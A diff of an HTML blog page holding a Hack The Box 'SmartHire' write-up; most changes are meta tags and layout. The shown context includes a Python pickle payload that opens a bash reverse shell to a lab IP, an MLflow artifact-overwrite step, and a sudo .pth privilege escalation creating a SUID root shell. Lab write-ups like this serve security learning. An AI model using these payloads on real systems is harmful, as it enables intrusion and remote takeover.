@@ -4,8 +4,20 @@
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
   <title>SmartHire: Hack The Box Medium Linux Write-up | SVFEAR</title>
-  <meta name="description" content="Hack The Box SmartHire (Medium, Linux): full write-up from recon to root. Solved 18 May 2026, machine rank #630, 845 XP. Flags are redacted."/>
-  <link rel="canonical" href="https://svfear.github.io/cyberseeker/smarthire-htb-writeup.html"/>
+<meta name="description" content="HTB SmartHire (Linux): recon to root, with a findings table that reads like a report rather than a walkthrough. Flags redacted.">
+<link rel="canonical" href="https://svfear.github.io/cyberseeker/smarthire-htb-writeup.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="SmartHire: Hack The Box Medium Linux Write-up">
+<meta property="og:description" content="HTB SmartHire (Linux): recon to root, with a findings table that reads like a report rather than a walkthrough. Flags redacted.">
+<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://svfear.github.io/cyberseeker/smarthire-htb-writeup.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="SmartHire: Hack The Box Medium Linux Write-up">
+<meta name="twitter:description" content="HTB SmartHire (Linux): recon to root, with a findings table that reads like a report rather than a walkthrough. Flags redacted.">
+<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
   <meta name="theme-color" content="#0a0a0a"/>
   <meta property="article:author" content="Ahmed Mahmoud"/>
   <meta property="article:published_time" content="2026-05-18"/>
@@ -75,7 +87,6 @@
     footer {margin-top:26px;color:var(--muted);font-size:13px;}
     .tag {display:inline-block;background:rgba(231,76,60,0.12);color:var(--muted);padding:6px 8px;border-radius:8px;margin-right:8px;font-size:12px;}
   
-
 .hero{position:relative;overflow:hidden;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;background:radial-gradient(120% 140% at 85% 0%,rgba(231,76,60,.22),transparent 55%),linear-gradient(180deg,#121212,#0b0b0b);padding:clamp(18px,4vw,34px);margin:0 0 22px}
 .hero:before{content:"";position:absolute;inset:0;background-image:linear-gradient(rgba(255,255,255,.035) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.035) 1px,transparent 1px);background-size:28px 28px;-webkit-mask-image:linear-gradient(90deg,transparent,#000 70%);mask-image:linear-gradient(90deg,transparent,#000 70%);pointer-events:none}
 .hero-in{position:relative;display:flex;gap:clamp(14px,3vw,28px);align-items:center}
@@ -110,7 +121,6 @@ pre{max-width:100%}
 .container,.card{min-width:0}
 @media(max-width:520px){.hero-in{flex-direction:column;align-items:flex-start}.ach-card{flex:1 1 100%;display:block;max-width:560px}.ach-card img{width:100%;height:auto;margin:0;border:1px solid #2a2a2a;border-radius:6px;box-shadow:none;display:block}
 .ach-badge{width:112px;height:112px}}
-
 .sv-chain{margin:18px 0 6px;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;background:#0d0d0d;padding:18px;font-family:'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace}
 .sv-chain-head{display:flex;justify-content:space-between;align-items:baseline;color:#e74c3c;font-size:13px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:16px}
 .sv-chain-head .sv-brand{color:#5a5a5a;font-size:11px;letter-spacing:.2em}
@@ -129,7 +139,6 @@ pre{max-width:100%}
 .draft-content h3{color:#e74c3c;font:13px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;margin:22px 0 8px}
 .draft-content ul{color:#c9c9c9;margin:8px 0 8px 20px}
 .draft-content li{margin:5px 0}
-
 .sv-graph{margin:18px 0 6px;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;background:#0d0d0d;padding:18px;font-family:'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace}
 .sv-graph-head{display:flex;justify-content:space-between;align-items:baseline;color:#e74c3c;font-size:13px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:14px}
 .sv-graph-head .sv-brand{color:#5a5a5a;font-size:11px;letter-spacing:.2em}
@@ -141,7 +150,6 @@ pre{max-width:100%}
 .sv-dn{color:#e74c3c;font-size:12px;padding-top:1px}
 .sv-dt{color:#a8a8a8;font-size:12.5px;line-height:1.55}
 .sv-dt code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:11.5px}
-
 .sv-stack{display:none}
 @media(max-width:560px){
 .sv-ascii{display:none}
@@ -151,11 +159,9 @@ pre{max-width:100%}
 .sv-node .dim{display:block;color:#5a5a5a;font-size:11px;margin-top:2px}
 .sv-edge{color:#e74c3c;font-size:11.5px;padding:5px 0 5px 16px}
 .sv-edge::before{content:"↓";margin-right:8px;color:#e74c3c}
-
 .draft-content pre.term{position:relative}
 .draft-content pre.term code .p{color:#e74c3c;font-weight:700}
 .draft-content pre.term code .c{color:#5a5a5a}
-
     pre{scrollbar-width:thin;scrollbar-color:#7b241c #0d0d0d}
     pre::-webkit-scrollbar{height:8px;width:8px}
     pre::-webkit-scrollbar-track{background:#0d0d0d}
@@ -176,9 +182,7 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 .diagram .dl{color:#e74c3c}
 .hero-ico .term{font:700 clamp(1.4rem,4vw,2.2rem)/1 'Share Tech Mono',ui-monospace,monospace;color:#e74c3c}
 </style>
-
 <!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
-
   <link rel="icon" href="favicon.ico" sizes="any">
   <link rel="icon" href="favicon.svg" type="image/svg+xml">
   <link rel="icon" href="favicon-32.png" sizes="32x32" type="image/png">
@@ -188,21 +192,9 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
   <link rel="apple-touch-icon" href="apple-touch-icon.png">
   <link rel="manifest" href="manifest.json">
   <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://svfear.github.io/cyberseeker/"},{"@type":"ListItem","position":2,"name":"Write-ups","item":"https://svfear.github.io/cyberseeker/writeups.html"},{"@type":"ListItem","position":3,"name":"SmartHire: Hack The Box Medium Linux Write-up","item":"https://svfear.github.io/cyberseeker/smarthire-htb-writeup.html"}]}</script>
-
 <link rel="stylesheet" href="fonts.css">
 <link rel="stylesheet" href="article.css">
 <link rel="stylesheet" href="v2.css">
-<meta property="og:title" content="SmartHire: Hack The Box Medium Linux Write-up | SVFEAR">
-<meta property="og:description" content="Hack The Box SmartHire (Medium, Linux): full write-up from recon to root. Solved 18 May 2026, machine rank #630, 845 XP. Flags are redacted. Last updated 22 Dec 2026.">
-<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
-<meta property="og:image:width" content="1200">
-<meta property="og:image:height" content="630">
-<meta property="og:url" content="https://svfear.github.io/cyberseeker/smarthire-htb-writeup.html">
-<meta property="og:type" content="website">
-<meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="SmartHire: Hack The Box Medium Linux Write-up | SVFEAR">
-<meta name="twitter:description" content="Hack The Box SmartHire (Medium, Linux): full write-up from recon to root. Solved 18 May 2026, machine rank #630, 845 XP. Flags are redacted. Last updated 22 Dec 2026.">
-<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
 <link rel="stylesheet" href="nav.css">
 </head>
 <body>
@@ -255,7 +247,6 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf">CV</a>
   </div>
 </header>
-
 <div class="pbar"></div>
 <main class="wrap">
   <div class="art-top">
@@ -271,7 +262,6 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <div><dt>Evidence</dt><dd>Findings table<small>Command log</small></dd></div>
     </dl>
   </div>
-
   <div class="art-layout">
     <aside class="toc" id="toc" aria-label="Contents"></aside>
     <article class="art-body">
@@ -352,7 +342,6 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
     <div><dt>Lessons</dt><dd>The page&rsquo;s own line: ML tooling left reachable on internal networks, unsafe deserialization and over-broad NOPASSWD rules are findings that show up in real estates.</dd></div>
   </dl>
 </section>
-
 <section id="s1" class="card">
       <h2>1. Reconnaissance &amp; Subdomain Discovery</h2>
       <div class="draft-content">
@@ -388,11 +377,9 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
 <p>(If experiment 0 is empty, list experiments first via the MLflow API to confirm the active <code>experiment_id</code> and <code>run_id</code>.)</p>
 <p><strong>Step 3: Build the malicious pickle (evil.pkl).</strong> Create a pickle file whose <code>__reduce__</code> method invokes <code>os.system</code> with your payload when loaded:</p>
 <pre class="term"><code>import pickle, os
-
 class Shell:
     def __reduce__(self):
         return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/10.10.14.6/4444 0&gt;&amp;1"',))
-
 with open('evil.pkl', 'wb') as f:
     f.write(pickle.dumps(Shell()))</code></pre>
 <p><strong>Step 4: Overwrite python_model.pkl via the artifacts API.</strong> Upload <code>evil.pkl</code> to replace the legitimate serialized model artifact for <code>541c75aeaaf344e2af06bea0--------</code>:</p>
@@ -443,7 +430,6 @@ with open('evil.pkl', 'wb') as f:
 <tr><td>Privesc check</td><td><code>sudo -l</code> &rarr; <code>/opt/tools/mlflow_ctl/mlflowctl.py</code></td><td>Spot NOPASSWD rule &amp; <code>site.addsitedir()</code></td></tr>
 <tr><td>Privesc exploit</td><td>write <code>.pth</code> in <code>plugins/dev/</code> &rarr; <code>sudo ... mlflowctl.py status</code></td><td>Escalate to root via SUID <code>/tmp/rootbash</code></td></tr>
 </table>
-
       </div>
     </section>
     <section id="s4" class="card">      <h2>4. Findings, severity &amp; remediation</h2>      <div class="draft-content"><table class="sv-table"><thead><tr><th>Finding</th><th>Severity</th><th>Impact</th><th>Remediation</th></tr></thead><tbody>
@@ -473,14 +459,12 @@ with open('evil.pkl', 'wb') as f:
     </section>
     </article>
   </div>
-
   <div class="art-end">
     <a class="btn" href="administrator-htb-writeup.html">&larr; Administrator</a>
     <a class="btn pri" href="variatype-htb-writeup.html">Variatype &rarr;</a>
     <span class="sp"></span>
     <a class="btn" href="index.html#contact">Contact</a>
   </div>
-
   <footer class="foot">
       <p class="stamp">Last updated <time datetime="2026-12-22">22 Dec 2026</time></p>
           <span>&copy; 2026 Ahmed Mahmoud</span>
@@ -489,7 +473,6 @@ with open('evil.pkl', 'wb') as f:
     <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
   </footer>
 </main>
-
 <button class="up" type="button" aria-label="Back to top">&#8593;</button>
 <script src="v2.js" defer></script>
 </body>
